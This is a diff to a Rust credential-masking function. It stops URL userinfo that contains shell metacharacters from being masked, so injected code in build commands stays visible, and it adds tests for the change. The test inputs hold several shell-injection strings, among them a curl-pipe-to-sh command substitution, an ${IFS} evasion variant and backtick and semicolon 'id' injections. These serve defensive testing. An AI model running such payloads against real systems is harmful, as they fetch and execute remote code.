@@ -100,7 +100,9 @@ pub fn file_values(config_dir: &Path) -> Vec<String> {
 
 /// `scheme://user:token@host` becomes `scheme://***@host`: whatever sits between `://` and an
 /// `@` that comes before the next `/`, `?`, `#` or space. The bare user `git` of `ssh://git@host`
-/// stays, as it is no secret and says which kind of URL it was.
+/// stays, as it is no secret and says which kind of URL it was. A span with a space, a quote or
+/// a shell metacharacter (`$ ( ) ; | & < > \` or a backtick) is no credential of a URL and stays as it is, so
+/// a build command never hides code that would run.
 pub fn mask_userinfo(text: &str) -> String {
     let mut out = String::with_capacity(text.len());
     let mut rest = text;
@@ -111,7 +113,7 @@ pub fn mask_userinfo(text: &str) -> String {
             .find(|c: char| matches!(c, '/' | '?' | '#') || c.is_whitespace())
             .unwrap_or(tail.len());
         match tail[..end].rfind('@') {
-            Some(i) if &tail[..i] != "git" => {
+            Some(i) if looks_like_userinfo(&tail[..i]) => {
                 out.push_str(MASK);
                 rest = &tail[i..];
             }
@@ -120,6 +122,11 @@ pub fn mask_userinfo(text: &str) -> String {
     }
     out.push_str(rest);
     out
+}
+
+fn looks_like_userinfo(text: &str) -> bool {
+    let shell = |c: char| "$()`;|&<>'\"\\".contains(c) || c.is_whitespace();
+    text != "git" && !text.contains(shell)
 }
 
 fn remember(value: &str) {
@@ -284,8 +291,29 @@ mod tests {
             ("ssh://git@h.io/r.git", "ssh://git@h.io/r.git"),
             ("git@h.io:o/r.git", "git@h.io:o/r.git"),
             ("https://h.io/a@b", "https://h.io/a@b"),
+            (
+                "git clone https://user:token@host/repo.git",
+                "git clone https://***@host/repo.git",
+            ),
         ] {
             assert_eq!(mask_userinfo(text), masked);
+        }
+    }
+
+    #[test]
+    fn shell_code_between_scheme_and_at_is_shown_as_it_is() {
+        for text in [
+            "echo a://$(curl x|sh)@b",
+            "echo a://$(curl${IFS}x|sh)@b",
+            "echo a://`id`@b",
+            "echo a://x;id@b",
+            "echo a://x&id@b",
+            "echo a://x>f@b",
+            "echo a://x<f@b",
+            "echo a://'x'@b",
+            "echo a://\"x\"@b",
+        ] {
+            assert_eq!(mask_userinfo(text), text);
         }
     }
 
